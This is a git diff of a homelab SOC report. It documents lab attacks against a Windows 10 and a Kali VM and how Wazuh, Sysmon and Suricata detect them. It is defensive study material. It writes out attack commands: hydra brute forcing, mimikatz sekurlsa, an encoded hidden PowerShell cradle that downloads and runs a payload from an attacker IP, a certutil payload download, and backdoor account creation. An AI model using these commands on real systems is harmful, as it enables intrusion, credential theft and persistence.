@@ -1,328 +1,218 @@
-# Wazuh SOC Homelab — Phase 1 & Phase 2 Attack Execution & Detection Report
+# Wazuh SOC Homelab — Phase 1–3 Attack Detection & NIDS Report
 
 > **Author:** Jaswanth  
-> **Lab Version:** Wazuh `v4.14.8` (All-in-One)  
+> **Stack:** Wazuh `v4.14.8` (All-in-One) + Sysmon + Real-Time FIM + Suricata `v8.0.9` NIDS  
 > **Last Updated:** December 2026  
-> **Status:** Phase 2 Complete — 11/12 Core Attack Objectives Detected (91.7%)
+> **Status:** Phase 3 Complete — Host (`11/12`, `91.7%`) + Network (`2/2` Suricata signatures verified via Rule `86601`)
 
 ---
 
 ## 1. Executive Summary
 
-This report documents the design, execution, custom detection engineering, and evaluation of a three-VM Security Operations Center (SOC) homelab built on **Wazuh SIEM/XDR** inside an isolated QEMU/KVM NAT network (`192.168.100.0/24`).
+This report documents an isolated QEMU/KVM Security Operations Center (SOC) homelab (`192.168.100.0/24`) correlating **host telemetry** and **network intrusion detection** inside **Wazuh v4.14.8**:
 
-- **Phase 1 Baseline (Attacks 1–5):** Evaluated Wazuh out-of-the-box detection across SSH brute force, Nmap port scanning, RDP brute force, Mimikatz credential dumping, and EICAR file dropping — achieving **3/5 (60%)** full detections.
-- **Phase 2 Expansion & Remediation (Attack 4 + Attacks 6–12):** Integrated **Sysmon** (`Microsoft-Windows-Sysmon/Operational`), real-time Linux **FIM** (`syscheck` with `realtime="yes"`), and custom rules (`100100`–`100110`) in `/var/ossec/etc/rules/local_rules.xml`. This **remediated Attack 4** (credential dumping) and expanded coverage across encoded PowerShell, scheduled tasks, crontab tampering, local account creation, registry persistence, LOLBin ingress transfer, and SMB lateral movement — bringing overall detection coverage to **11/12 (91.7%)**.
+- **Phase 1 (Attacks 1–5):** Baseline evaluation across SSH brute force, Nmap scanning, RDP brute force, Mimikatz, and EICAR (`3/5`, `60%`).
+- **Phase 2 (Attack 4 Remediation + Attacks 6–12):** Added Sysmon, real-time Linux FIM, and custom rules `100100`–`100110` (`11/12`, `91.7%` host coverage).
+- **Phase 3 (Suricata v8.0.9 NIDS):** Added network-layer IDS monitoring `192.168.100.0/24` with `/var/log/suricata/eve.json` ingested into Wazuh via built-in Rule `86601` — closing the **Attack 11a HTTP C2 beacon** blind spot (`sid:1000002`) and adding wire-level **Attack 12 SMB scan** detection (`sid:1000001`).
 
-For full architecture diagrams, VM specs, and deployment scripts, see [`setup-and-lab-architecture/architecture.md`](../setup-and-lab-architecture/architecture.md). For complete supporting screenshots, browse [`screenshots/`](../screenshots/).
+### Architecture Diagram
+
+```mermaid
+flowchart LR
+    subgraph HostLayer["Host & Network Endpoints (QEMU/KVM 192.168.100.0/24)"]
+        W["win10-victim (192.168.100.81)<br/>• Windows Security Events (4688, 4720, 4625)<br/>• Sysmon (Event ID 13, Event ID 3)<br/>• wazuh-agent"]
+        K["kali-attacker (192.168.100.204)<br/>• Attack Tools (nmap, smbclient, HTTP server)<br/>• Wazuh FIM (/etc/crontab)<br/>• Suricata v8.0.9 NIDS (eve.json)<br/>• wazuh-agent"]
+    end
+
+    subgraph NetworkFlow["Simulated Traffic"]
+        N1["Attack 12: Nmap SMB Scan (:445) + smbclient"]
+        N2["Attack 11: HTTP C2 Beacon (GET /beacon :80) & certutil download"]
+    end
+
+    subgraph SIEM["Wazuh SOC Server (bercht-2009 | 192.168.100.179)"]
+        M["wazuh-manager (Port 1514/tcp)<br/>• local_rules.xml (100100–100110)<br/>• Built-in Suricata decoder (Rule 86601)"]
+        I["wazuh-indexer"]
+        D["wazuh-dashboard (https://192.168.100.179)"]
+    end
+
+    K --> N1 --> W
+    W --> N2 --> K
+    W -->|"Agent Logs (1514/tcp)"| M
+    K -->|"FIM + Suricata eve.json (1514/tcp)"| M
+    M --> I --> D
+```
 
 ### Environment Snapshot
 
 | Host | OS | IP Address | Role |
 | :--- | :--- | :--- | :--- |
-| `bercht-2009` (`wazuh-server`) | Ubuntu Linux | `192.168.100.179` | Wazuh Manager, Indexer & Dashboard (`v4.14.8`) |
-| `kali-attacker` | Kali Linux | `192.168.100.204` | Attacker host + monitored Linux agent |
-| `win10-victim` (`DESKTOP-72VL7SS`) | Windows 10 | `192.168.100.81` | Monitored Windows endpoint (victim) |
-
-- **Telemetry Channels:** Windows Security EventChannel (`4688` w/ command lines, `4720`, `4625`), Sysmon (`Microsoft-Windows-Sysmon/Operational`), Linux auth/`sudo`, and FIM (`syscheck` with `realtime="yes"`).
-- **Custom Rules File:** `/var/ossec/etc/rules/local_rules.xml` (reference copy: [`setup-and-lab-architecture/local_rules.xml`](../setup-and-lab-architecture/local_rules.xml)).
+| `bercht-2009` | Ubuntu 22.04 | `192.168.100.179` | Wazuh `v4.14.8` Manager, Indexer & Dashboard |
+| `win10-victim` (`DESKTOP-72VL7SS`) | Windows 10 | `192.168.100.81` | Monitored Windows endpoint |
+| `kali-attacker` (`bercht`) | Kali Linux | `192.168.100.204` | Attacker host, Linux agent & PoC Suricata `v8.0.9` sensor |
 
 ---
 
-## 2. Attack Coverage Matrix
+## 2. Host + Network Detection Coverage
 
-| Attack # | Attack Name / Technique | Source → Target | MITRE ATT&CK | Wazuh Rule ID | Level | Telemetry Source | Status |
-| :--- | :--- | :--- | :--- | :--- | :---: | :--- | :--- |
-| **Attack 1** | SSH Brute Force | `kali-attacker` → `127.0.0.1` | `T1110.001` | `5712` | **10** | Linux `sshd` auth logs | **Detected** |
-| **Attack 2** | Network Port Scan (`nmap -sS -sV`) | `kali-attacker` → `win10-victim` | `T1046` | `60642` / `67027` *(noise only)* | **3** | Windows Event Log (no network sensor) | **Not Detected (Gap)** |
-| **Attack 3** | RDP Brute Force | `kali-attacker` → `win10-victim` | `T1110.001` | Event `4625` alerts | — | Windows Security Event ID `4625` | **Detected** |
-| **Attack 4** | Credential Dumping (Mimikatz) *(Phase 1 → Remediated)* | Local on `win10-victim` | `T1003` | `100100`, `100101` *(was `67027`)* | **12** | Sysmon EID `1` & Windows Event ID `4688` | **Completed (Remediated)** |
-| **Attack 5** | Malware File Drop (EICAR) | Local on `win10-victim` | `T1204.002` | `syscheck` FIM alerts | — | Wazuh FIM / `syscheck` | **Detected** |
-| **Attack 6** | Encoded PowerShell Execution | Local on `win10-victim` | `T1059.001` | `100103` *(if_sid `67027`)* | **12** | Windows Event ID `4688` | **Completed** |
-| **Attack 7** | Scheduled Task Persistence (`schtasks`) | Local on `win10-victim` | `T1053.005` | `100104` *(if_sid `67027`)* | **10** | Windows Event ID `4688` | **Completed** |
-| **Attack 8** | Crontab / FIM Persistence (`/etc/crontab`) | Local on `kali-attacker` | `T1053.003` | `550` (+ `5402` sudo) | **7** | Wazuh FIM / `syscheck` (`realtime="yes"`) | **Completed** |
-| **Attack 9** | Local Account Creation (`net user backdoor /add`) | Local on `win10-victim` | `T1136.001` | `100105` *(if_sid `67027`)* | **10** | Windows Event ID `4688` & `4720` | **Completed** |
-| **Attack 10** | Registry Run-Key Persistence (`HKCU\...\Run`) | Local on `win10-victim` | `T1547.001` | `92302` / `92041` *(built-in)*; `100106` *(custom)* | **6 / 10 / 12** | Sysmon Event ID `13` | **Completed** |
-| **Attack 11a** | PowerShell HTTP C2 Beacon *(Original — Blocked)* | `win10-victim` → `kali-attacker` | `T1071.001` | `100107` / `100108` *(did not fire)* | **3 / 12** | Sysmon Event ID `3` (`rule: null`) | **Pivoted → 11b** |
-| **Attack 11b** | Ingress Tool Transfer (`certutil.exe`) *(Replacement)* | `win10-victim` ← `kali-attacker` | `T1105` | `100109` *(if_sid `67027`)* | **12** | Windows Event ID `4688` | **Completed** |
-| **Attack 12** | SMB Lateral Movement & Share Enumeration | `kali-attacker` → `win10-victim` | `T1021.002`, `T1135` | `100110` *(if_sid `60122`)* | **10** | Windows Event ID `4625` (Logon Type `3`) | **Completed** |
+| Attack | Technique | Source → Target | MITRE | Host Rule (Level) | Network Rule (Level) | Telemetry | Status |
+| :--- | :--- | :--- | :--- | :--- | :--- | :--- | :--- |
+| **1** | SSH Brute Force | `kali` → `127.0.0.1` | `T1110.001` | `5712` (**10**) | — | Linux `sshd` | Detected |
+| **2** | Full-Port Nmap SYN Scan (`-p-`) | `kali` → `win10` | `T1046` | `60642`/`67027` (noise) | *Not scoped (see §7)* | Host logs only | Host Gap |
+| **3** | RDP Brute Force | `kali` → `win10` | `T1110.001` | Event `4625` | — | Win Security `4625` | Detected |
+| **4** | Mimikatz Credential Dumping | `win10` (local) | `T1003` | `100100`, `100101` (**12**) | — | Sysmon `1`, Event `4688` | Remediated |
+| **5** | Malware File Drop (EICAR) | `win10` (local) | `T1204.002` | `syscheck` FIM | — | Wazuh FIM | Detected |
+| **6** | Encoded PowerShell | `win10` (local) | `T1059.001` | `100103` (**12**) | — | Win Event `4688` | Detected |
+| **7** | Scheduled Task Persistence | `win10` (local) | `T1053.005` | `100104` (**10**) | — | Win Event `4688` | Detected |
+| **8** | Crontab Persistence | `kali` (local) | `T1053.003` | `550` (**7**), `5402` (**3**) | — | Linux FIM (`realtime`) | Detected |
+| **9** | Local Account Creation | `win10` (local) | `T1136.001` | `100105` (**10**) | — | Win Event `4688`/`4720` | Detected |
+| **10** | Registry Run-Key Persistence | `win10` (local) | `T1547.001` | `92302` (**6**), `92041` (**10**), `100106` (**12**) | — | Sysmon EID `13` | Detected |
+| **11a** | HTTP C2 Beacon (`GET /beacon`) | `win10` → `kali:80` | `T1071.001` | `rule: null` *(gap)* | **`86601`** / `sid:1000002` (**3**) | Sysmon `3` + Suricata | **Closed (NIDS)** |
+| **11b** | Ingress Transfer (`certutil.exe`) | `win10` ← `kali:80` | `T1105` | `100109` (**12**) | — | Win Event `4688` | Detected |
+| **12** | SMB Scan & Share Enumeration | `kali` → `win10:445` | `T1021.002`, `T1135` | `100110` (**10**) | **`86601`** / `sid:1000001` (**3**) | Event `4625` + Suricata | **Host + NIDS** |
 
-> **Detection Score:** Phase 1 baseline `3/5` (60%) → Combined final score **`11/12` (91.7%)** across unique attack objectives (excluding Attack 11a, superseded by Attack 11b).
-
----
-
-## 3. Detailed Walkthrough per Attack
-
-Each entry below intentionally embeds **one primary proof-of-evidence screenshot**. Additional terminal captures, attacker-side views, and dashboard variants are stored in [`screenshots/`](../screenshots/).
+> Custom rules reference: [`setup-and-lab-architecture/local_rules.xml`](../setup-and-lab-architecture/local_rules.xml) and [`setup-and-lab-architecture/suricata-local.rules`](../setup-and-lab-architecture/suricata-local.rules).
 
 ---
 
-### Attack 1 — SSH Brute Force (`T1110.001`) · **Detected**
+## 3. Phase 3 NIDS Implementation & Verified Alerts (Suricata v8.0.9)
 
-- **Commands Used** ([`01_ssh_bruteforce.sh`](../attacks/01_ssh_bruteforce.sh)):
-  ```bash
-  hydra -l lab-user-does-not-exist -P /usr/share/wordlists/rockyou.txt -t 4 ssh://127.0.0.1
-  ```
-- **What Happens If Undetected:** An attacker running automated password guessing against SSH can eventually gain unauthorized shell access, harvest local credentials, install persistent backdoors, or pivot deeper into the internal subnet — all while `sshd` authentication noise blends into routine logs.
-- **Detection:** Built-in Wazuh Rule `5712` (Level `10`, *"sshd: brute force trying to get access to the system. Non existent user."*) fired **3 hits** on `kali-attacker`.
-- **Additional Evidence:** [baseline](../screenshots/attack1-dashboard-before.png) · [kali commands](../screenshots/attack1-kali-commands.png) · [single alert](../screenshots/attack1-alert-nonexistent-user.png)
+Suricata `v8.0.9` runs in `AF_PACKET` IDS mode on `kali-attacker` (`HOME_NET: "[192.168.100.0/24]"`), writing alerts to `/var/log/suricata/eve.json`, forwarded via `wazuh-agent` (`<log_format>json</log_format>`). Syntax validation via `sudo suricata -T -c /etc/suricata/suricata.yaml -v` confirmed **2 rules loaded, 0 failed**.
 
-![Attack 1 proof — SSH brute force Rule 5712 alerts](../screenshots/attack1-dashboard-alerts.png)
+### Verified Alerts (`alerts.json` on `bercht-2009`)
 
----
+| Timestamp | Agent | Wazuh Rule | SID | Signature | Flow |
+| :--- | :--- | :---: | :---: | :--- | :--- |
+| `2026-12-25T21:24:58.251+0530` | `kali-attacker` | `86601` (Level `3`) | `1000001` | `SOC-LAB Nmap SMB Port 445 Scan Detected` | `192.168.100.204` → `192.168.100.81` |
+| `2026-12-25T21:26:36.267+0530` | `kali-attacker` | `86601` (Level `3`) | `1000002` | `SOC-LAB HTTP C2 Beacon GET /beacon Detected` | `192.168.100.81` → `192.168.100.204` |
 
-### Attack 2 — Network Port Scan (`T1046`) · **Not Detected (Host-Based Gap)**
+- **Additional Evidence:** [`alerts.json` `jq` output](../screenshots/phase3-suricata-terminal-alerts-json.png) · [PowerShell beacon + Kali Nmap/HTTP server + `ossec.log`](../screenshots/phase3-suricata-alert-payload.png)
 
-- **Commands Used** ([`02_nmap_scan.sh`](../attacks/02_nmap_scan.sh)):
-  ```bash
-  nmap -sS -sV -p- 192.168.100.81
-  ```
-- **What Happens If Undetected:** Full-port SYN scanning reveals exposed services and software versions (RDP, SMB, WinRM, unpatched daemons), giving an attacker the exact blueprint needed to select targeted exploits and brute-force entry points without raising host alarms.
-- **Detection:** Routine Windows telemetry only (Rules `60642` and `67027`, Level `3`). Because Wazuh analyzes OS logs rather than raw wire traffic, a TCP SYN scan leaving no login or process event goes unalerted without a network sensor (e.g., Suricata) or firewall drop logging.
-- **Additional Evidence:** [nmap output](../screenshots/attack2-nmap-output.png) · [stealth scan before](../screenshots/attack2-stealth-scan-before.png) · [victim report](../screenshots/attack2-nmap-victim-report.png) · [dashboard 2](../screenshots/attack2-dashboard-during-scan-2.png)
+![Phase 3 proof — Suricata Rule 86601 alerts in Wazuh Dashboard](../screenshots/phase3-suricata-dashboard-rule-86601.png)
 
-![Attack 2 proof — Background telemetry only during Nmap SYN scan](../screenshots/attack2-dashboard-during-scan.png)
+### Key Troubleshooting Resolved
+- **Sysmon EID 3 `rule: null` (Attack 11a):** Temporary `<logall_json>yes</logall_json>` inspection showed `powershell.exe → 192.168.100.204` arrived undecoded (`rule/level/groups: null`). Pivoted host detection to `certutil.exe` (`100109`, `T1105`), closed the beacon gap at the network layer (`sid:1000002`), and reverted `logall_json` to `no`.
+- **`smbclient` syntax & access error:** Fixed unclosed quote (`dquote>`) from multi-line paste; `NT_STATUS_ACCESS_DENIED` on anonymous `-N` enumeration is expected Windows 10 behavior.
+- **`wazuh-agent` XML error (`1226` / `1230`):** Duplicate closing tag in `/var/ossec/etc/ossec.conf` (2 `<ossec_config>` openings vs. 3 closings). Removing the extra `</ossec_config>` restored clean `eve.json` collection.
+- **Manager reachability (`ERROR: 1216`) & HTTP listener:** Started `bercht-2009` (confirmed `1514/tcp` open via `nc -zv`) and launched `python3 -m http.server 80` on `kali-attacker` so the PowerShell `GET /beacon` completed (HTTP `404`).
 
 ---
 
-### Attack 3 — RDP Brute Force (`T1110.001`) · **Detected**
+## 4. Incident Investigation Walkthrough (Tier 1 → Tier 2)
 
-- **Commands Used** ([`03_rdp_bruteforce.sh`](../attacks/03_rdp_bruteforce.sh)):
-  ```bash
-  hydra -l <winuser> -P /tmp/rdp-wordlist.txt -t 2 -w 3 rdp://192.168.100.81
-  ```
-- **What Happens If Undetected:** Successful RDP compromise gives an attacker full interactive GUI control over the Windows endpoint — enabling direct tool staging, credential dumping, disabling defenses, or deploying ransomware across the host and accessible shares.
-- **Detection:** Windows Security Event ID `4625` (failed logon, Logon Type `3`) flooded the dashboard with clear attribution: targeted account (`bercht`) and attacker source IP (`192.168.100.204`) on `DESKTOP-72VL7SS`.
-- **Additional Evidence:** [kali commands](../screenshots/attack3-kali-commands.png) · [4625 flood dashboard](../screenshots/attack3-dashboard-4625-flood.png)
+A chronological triage of the correlated Attack 12 / Attack 11 chain inside Wazuh:
 
-![Attack 3 proof — Event 4625 alert detail attributing attacker IP 192.168.100.204](../screenshots/attack3-alert-detail-attacker-ip.png)
+1. **Initial Alert (Network Layer — Tier 1):** At `21:24:58`, Wazuh Rule `86601` (`sid:1000001`) fires on `kali-attacker` showing TCP SYN activity from `192.168.100.204` to `192.168.100.81:445` (SMB recon).
+2. **Host Pivot (Lateral Movement):** Filtering `win10-victim` events for source `192.168.100.204` surfaces Rule `100110` (Level `10`, Event `4625` Type `3`) — failed SMB logon attempts against `bercht`, `Administrator`, and `backdoor` — confirming active credential probing rather than benign scanning.
+3. **Second Network Alert (C2 Beacon):** At `21:26:36`, Rule `86601` (`sid:1000002`) flags outbound HTTP `GET /beacon` from `192.168.100.81` → `192.168.100.204:80`.
+4. **Host Pivot (Ingress Transfer — Tier 2):** Querying `win10-victim` Event `4688` rules reveals Rule `100109` (Level `12`, `T1105`) capturing `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt`.
+5. **Verdict & Containment:** **True Positive — Unauthorized internal recon + LOLBin payload staging.** Recommended immediate actions: isolate `192.168.100.81` from `192.168.100.0/24`, block `192.168.100.204` on host/perimeter firewalls, remove `C:\Windows\Temp\payload.txt` and clear `certutil` cache, inspect for persistence (`schtasks`, `HKCU\...\Run`, rogue accounts), and reset targeted credentials.
 
 ---
 
-### Attack 4 — Credential Dumping with Mimikatz (`T1003`) · **Completed (Phase 1 Remediated)**
+## 5. Alert Severity & Triage Decisions
 
-- **Phase 1 Status:** Partial — only generic process creation (`67027`, Level `3`) fired, with no high-severity credential-dumping rule.
-- **Commands Used** ([`04_mimikatz_commands.txt`](../attacks/04_mimikatz_commands.txt)):
-  ```powershell
-  # Safe verification trigger (Event 4688 -> Rule 100101)
-  cmd.exe /c "echo mimikatz sekurlsa::"
+| Tier / Severity | Rules | Triage Rationale & SLA |
+| :--- | :--- | :--- |
+| **Level 3–7** *(Contextual / Low–Medium)* | `86601` (raw Suricata), `5402` (`sudo`), `550` (FIM), `92302` | Built-in base signals for correlation and hunting. Low individually because noisy or non-malicious alone; reviewed in queues or elevated via child rules. |
+| **Level 10** *(High Priority)* | `5712`, `100104`, `100105`, `100110`, `92041` | Brute force, SMB probing, scheduled tasks, or rogue account creation — strong indicator of active tampering or recon. Immediate Tier 1/2 validation. |
+| **Level 12** *(Critical)* | `100100`, `100101`, `100103`, `100106`, `100109` | High-confidence credential dumping, encoded PowerShell, Run-key persistence, or LOLBin staging. Escalate immediately for containment and scoping. |
 
-  # Direct execution (Sysmon EID 1 + Event 4688 -> Rules 100100 & 100101)
-  C:\Windows\Temp\mimikatz.exe
-  # Interactive Phase 1 commands:
-  # mimikatz # privilege::debug
-  # mimikatz # sekurlsa::logonpasswords
-  ```
-- **What Happens If Undetected:** Credential dumpers extract plaintext passwords, NTLM hashes, and Kerberos tickets directly from LSASS memory. Attackers can immediately move laterally using stolen credentials (*Pass-the-Hash* / *Pass-the-Ticket*) and escalate to Domain Admin without triggering password-guessing alerts.
-- **Detection (Remediated):**
-  - Custom Rule `100100` (Level `12`): *"Mimikatz execution detected via Sysmon (Image: `C:\Windows\Temp\mimikatz.exe`)"*
-  - Custom Rule `100101` (Level `12`): *"Credential dumping command detected (Event 4688)"* — matched both `cmd.exe /c "echo mimikatz sekurlsa::"` and `C:\Windows\Temp\mimikatz.exe`.
-- **Additional Evidence:** [Phase 1 console](../screenshots/attack4-mimikatz-console.png) · [Phase 1 dashboard](../screenshots/attack4-dashboard-process-alert.png) · [Phase 1 detail](../screenshots/attack4-alert-detail-process.png) · [Sysmon verification](../screenshots/attack4-sysmon-net-verification.png)
-
-![Attack 4 proof — Custom Rules 100100 and 100101 firing at Level 12](../screenshots/attack4-remediation-rules-100100-100101.png)
+> **Tuning Note:** Suricata alerts currently inherit Wazuh's default Level `3` (`86601`). In production, wrap high-confidence SIDs (`1000001`/`1000002`) in custom child rules (`<if_sid>86601</if_sid>`) to promote them to Level `10`–`12`.
 
 ---
 
-### Attack 5 — Malware File Drop / EICAR Test File (`T1204.002`) · **Detected**
+## 6. Attack Evidence Summary (Phase 1 & Phase 2)
 
-- **Commands Used** ([`05_eicar_drop.ps1`](../attacks/05_eicar_drop.ps1)):
-  ```powershell
-  Invoke-WebRequest -Uri "https://secure.eicar.org/eicar.com.txt" -OutFile C:\Windows\Temp\eicar.txt
-  ```
-- **What Happens If Undetected:** Staged executables, scripts, or ransomware payloads dropped in writable folders like `C:\Windows\Temp` remain dormant until triggered by the attacker, a user, or a scheduled task — potentially leading to full system encryption, spyware execution, or remote access trojan installation.
-- **Detection:** Wazuh File Integrity Monitoring (`syscheck`) on `win10-victim` immediately recorded both file **added** and **deleted** events with path and cryptographic hash metadata for threat-intelligence enrichment.
+One primary proof screenshot per attack; additional captures live in [`screenshots/`](../screenshots/).
 
-![Attack 5 proof — Wazuh FIM dashboard detecting EICAR drop and deletion](../screenshots/attack5-dashboard-fim-hash.png)
+### Attack 1 — SSH Brute Force (`T1110.001`) · Rule `5712` (Level `10`)
+- [`01_ssh_bruteforce.sh`](../attacks/01_ssh_bruteforce.sh): `hydra -l lab-user-does-not-exist -P /usr/share/wordlists/rockyou.txt -t 4 ssh://127.0.0.1` — 3 hits on `kali-attacker`.
+- More: [baseline](../screenshots/attack1-dashboard-before.png) · [kali cmds](../screenshots/attack1-kali-commands.png) · [detail](../screenshots/attack1-alert-nonexistent-user.png)
 
----
+![Attack 1 — SSH brute force Rule 5712](../screenshots/attack1-dashboard-alerts.png)
 
-### Attack 6 — Encoded PowerShell Execution (`T1059.001`) · **Completed**
+### Attack 2 — Nmap Full-Port SYN Scan (`T1046`) · Host Gap
+- [`02_nmap_scan.sh`](../attacks/02_nmap_scan.sh): `nmap -sS -sV -p- 192.168.100.81` — generated only Level `3` OS noise (`60642`/`67027`), motivating Phase 3 NIDS.
+- More: [nmap output](../screenshots/attack2-nmap-output.png) · [stealth before](../screenshots/attack2-stealth-scan-before.png) · [victim report](../screenshots/attack2-nmap-victim-report.png) · [dashboard 2](../screenshots/attack2-dashboard-during-scan-2.png)
 
-- **Commands Used** ([`06_encoded_powershell.ps1`](../attacks/06_encoded_powershell.ps1)):
-  ```powershell
-  powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEAMAAwAC4AMgAwADQAOgA4ADAAMAAwAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA=
-  ```
-  *Decoded UTF-16LE payload:*
-  ```powershell
-  IEX (New-Object Net.WebClient).DownloadString('http://192.168.100.204:8000/payload.ps1')
-  ```
-- **What Happens If Undetected:** Attackers abuse Base64 encoding and `-W Hidden` flags to evade naive string signatures and run fileless download-and-execute cradles directly in memory — delivering post-exploitation frameworks (e.g., Cobalt Strike, Sliver, reverse shells) without writing malware to disk.
-- **Detection:** Initially logged only as Rule `67027` (Level `3`). After adding custom Rule `100103` (Level `12`, `if_sid 67027`, MITRE `T1059.001`), the alert escalated immediately with full command-line visibility (`2026-12-24T18:11:26.286+0530`).
-- **Additional Evidence:** [baseline 67027 terminal](../screenshots/attack6-terminal-baseline-67027.png) · [rule 100103 terminal](../screenshots/attack6-terminal-rule-100103.png)
+![Attack 2 — Background telemetry only during full-port scan](../screenshots/attack2-dashboard-during-scan.png)
 
-![Attack 6 proof — Custom Rule 100103 alert for encoded PowerShell](../screenshots/attack6-dashboard-rule-100103.png)
+### Attack 3 — RDP Brute Force (`T1110.001`) · Event `4625`
+- [`03_rdp_bruteforce.sh`](../attacks/03_rdp_bruteforce.sh): `hydra -l <winuser> -P /tmp/rdp-wordlist.txt -t 2 -w 3 rdp://192.168.100.81` — attributed `bercht` failures to `192.168.100.204`.
+- More: [kali cmds](../screenshots/attack3-kali-commands.png) · [4625 flood](../screenshots/attack3-dashboard-4625-flood.png)
 
----
+![Attack 3 — Event 4625 detail with attacker IP](../screenshots/attack3-alert-detail-attacker-ip.png)
 
-### Attack 7 — Scheduled Task Persistence (`T1053.005`) · **Completed**
+### Attack 4 — Mimikatz Credential Dumping (`T1003`) · Rules `100100`, `100101` (Level `12`)
+- [`04_mimikatz_commands.txt`](../attacks/04_mimikatz_commands.txt): `C:\Windows\Temp\mimikatz.exe` and `cmd.exe /c "echo mimikatz sekurlsa::"` — remediated from Phase 1 `67027` noise.
+- More: [Phase 1 console](../screenshots/attack4-mimikatz-console.png) · [Phase 1 dashboard](../screenshots/attack4-dashboard-process-alert.png) · [detail](../screenshots/attack4-alert-detail-process.png) · [Sysmon check](../screenshots/attack4-sysmon-net-verification.png)
 
-- **Commands Used** ([`07_scheduled_task_persistence.ps1`](../attacks/07_scheduled_task_persistence.ps1)):
-  ```powershell
-  schtasks /create /tn "WindowsUpdater" /tr "cmd.exe /c calc.exe" /sc onlogon /f
-  schtasks /query /tn "WindowsUpdater"
-  ```
-- **What Happens If Undetected:** Masqueraded tasks (e.g., `WindowsUpdater`) guarantee malicious code automatically re-executes at every logon or boot — surviving reboots, credential resets, and manual process termination, and allowing long-term attacker dwell time.
-- **Detection:** Custom Rule `100104` (Level `10`, `if_sid 67027`, MITRE `T1053.005`) captured the full `schtasks.exe /create` command line at `2026-12-24T18:23:56.723+0530`.
-- **Additional Evidence:** [win10 cmd](../screenshots/attack7-win10-schtasks-cmd.png) · [rule 100104 terminal](../screenshots/attack7-terminal-rule-100104.png)
+![Attack 4 — Rules 100100 and 100101 at Level 12](../screenshots/attack4-remediation-rules-100100-100101.png)
 
-![Attack 7 proof — Custom Rule 100104 alert for scheduled task creation](../screenshots/attack7-dashboard-rule-100104.png)
+### Attack 5 — EICAR Malware Drop (`T1204.002`) · Wazuh FIM
+- [`05_eicar_drop.ps1`](../attacks/05_eicar_drop.ps1): `Invoke-WebRequest -Uri "https://secure.eicar.org/eicar.com.txt" -OutFile C:\Windows\Temp\eicar.txt` — `syscheck` logged creation, deletion, and hashes.
 
----
+![Attack 5 — FIM detecting EICAR drop](../screenshots/attack5-dashboard-fim-hash.png)
 
-### Attack 8 — Linux Crontab / FIM Persistence (`T1053.003`) · **Completed**
+### Attack 6 — Encoded PowerShell (`T1059.001`) · Rule `100103` (Level `12`)
+- [`06_encoded_powershell.ps1`](../attacks/06_encoded_powershell.ps1): `powershell.exe -NoP -NonI -W Hidden -enc ...` (decodes to `IEX (New-Object Net.WebClient).DownloadString('http://192.168.100.204:8000/payload.ps1')`).
+- More: [baseline 67027](../screenshots/attack6-terminal-baseline-67027.png) · [100103 terminal](../screenshots/attack6-terminal-rule-100103.png)
 
-- **Commands Used** ([`08_crontab_fim_persistence.sh`](../attacks/08_crontab_fim_persistence.sh)):
-  ```bash
-  sudo cp /etc/crontab /etc/crontab.bak
-  echo '# * * * * * root /bin/true # wazuh-attack8-test' | sudo tee -a /etc/crontab
-  echo '# wazuh-attack8-realtime-test' | sudo tee -a /etc/crontab
-  ```
-- **What Happens If Undetected:** Unauthorized edits to `/etc/crontab` allow root-level recurring execution of reverse shells, cryptominers, or exfiltration scripts every minute — silently maintaining privileged persistence across system reboots.
-- **Detection:** Built-in Wazuh FIM Rule `550` (Level `7`, `syscheck.path: "/etc/crontab"`, `event: "modified"`) captured exact line-level `syscheck.diff` entries, accompanied by Rule `5402` (Level `3`) for `sudo`.
-- **Key Operational Lesson:** After restarting `wazuh-agent`, `wazuh-syscheckd` must complete its initial baseline scan before real-time `inotify` alerts fire for newly modified files.
-- **Additional Evidence:** [Rule 550 dashboard](../screenshots/attack8-dashboard-fim-rule-550.png)
+![Attack 6 — Rule 100103 encoded PowerShell](../screenshots/attack6-dashboard-rule-100103.png)
 
-![Attack 8 proof — Rule 550 real-time FIM diff for /etc/crontab](../screenshots/attack8-terminal-fim-crontab-diff.png)
+### Attack 7 — Scheduled Task Persistence (`T1053.005`) · Rule `100104` (Level `10`)
+- [`07_scheduled_task_persistence.ps1`](../attacks/07_scheduled_task_persistence.ps1): `schtasks /create /tn "WindowsUpdater" /tr "cmd.exe /c calc.exe" /sc onlogon /f`.
+- More: [win10 cmd](../screenshots/attack7-win10-schtasks-cmd.png) · [100104 terminal](../screenshots/attack7-terminal-rule-100104.png)
 
----
+![Attack 7 — Rule 100104 scheduled task creation](../screenshots/attack7-dashboard-rule-100104.png)
 
-### Attack 9 — Local Account Creation (`T1136.001`) · **Completed**
+### Attack 8 — Crontab Persistence (`T1053.003`) · Rule `550` (Level `7`)
+- [`08_crontab_fim_persistence.sh`](../attacks/08_crontab_fim_persistence.sh): appended test entries to `/etc/crontab` — captured via real-time `syscheck.diff` after baseline scan.
+- More: [Rule 550 dashboard](../screenshots/attack8-dashboard-fim-rule-550.png)
 
-- **Commands Used** ([`09_local_account_creation.ps1`](../attacks/09_local_account_creation.ps1)):
-  ```powershell
-  net user backdoor P@ssw0rd123! /add
-  net user backdoor
-  ```
-- **What Happens If Undetected:** Rogue local accounts give attackers resilient backup access even if the originally compromised password is changed or the initial foothold is cleaned up. If subsequently added to `Administrators` or `Remote Desktop Users`, the attacker retains full privileged control.
-- **Detection:** Custom Rule `100105` (Level `10`, `if_sid 67027`, MITRE `T1136.001`) matched the `net1 user backdoor ... /add` command line in Event ID `4688` at `2026-12-24T18:47:07.530+0530` alongside native Event ID `4720`.
-- **Additional Evidence:** [win10 cmd](../screenshots/attack9-win10-net-user-cmd.png) · [rule 100105 terminal](../screenshots/attack9-terminal-rule-100105.png)
+![Attack 8 — Rule 550 crontab FIM diff](../screenshots/attack8-terminal-fim-crontab-diff.png)
 
-![Attack 9 proof — Custom Rule 100105 alert for local account creation](../screenshots/attack9-dashboard-rule-100105.png)
+### Attack 9 — Local Account Creation (`T1136.001`) · Rule `100105` (Level `10`)
